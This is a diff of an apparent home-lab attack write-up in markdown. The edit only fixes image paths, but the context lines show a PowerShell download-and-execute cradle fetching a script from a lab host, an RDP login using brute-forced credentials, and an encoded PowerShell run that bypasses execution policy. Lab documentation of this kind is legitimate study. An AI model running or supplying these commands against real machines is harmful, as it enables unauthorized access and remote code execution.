@@ -80,7 +80,7 @@ echo -n "IEX (New-Object Net.WebClient).DownloadString('http://192.168.20.12:808
 <br>
 
 **Results**:
-![Encoding 'Malicious' Command](../images\make-script-string.png)
+![Encoding 'Malicious' Command](../images/make-script-string.png)
 * There should be a long string output, which is the UTF16LE/base64 encoded command to run the script (`updates.ps1`)
 
 <br><br>
@@ -101,10 +101,10 @@ xfreerdp3 /v:<Victim_IP> /u:<Victim Account Name> /cert:ignore +clipboard
 <br>
 
 **Results:**
-![RDP Command Prompt](../images\remote-desktop-to-w10vm.png)
+![RDP Command Prompt](../images/remote-desktop-to-w10vm.png)
 * Press `Enter` when prompts for `Domain:` (Not within a Domain), and for `Password:` input the user's exploited password credential (from brute force attack).
 * Opens a **remote window** with the Windows 10 VM's UI:
-![Remote Window](../images\rdp-window10-open.png)
+![Remote Window](../images/rdp-window10-open.png)
 
 <br><br>
 
@@ -125,7 +125,7 @@ powershell.exe -NoProfile -ExecutionPolicy Bypass -NoExit -EncodedCommand <Encod
 <br>
 
 **Results:**
-![Remote Window Command Prompt Executable](../images\cmdline-final-attack.png)
+![Remote Window Command Prompt Executable](../images/cmdline-final-attack.png)
 * Displays the computer name: `DESKTOP-JME75AT
 * Displays Account Username: `test`
 * Displays Network Configuration:
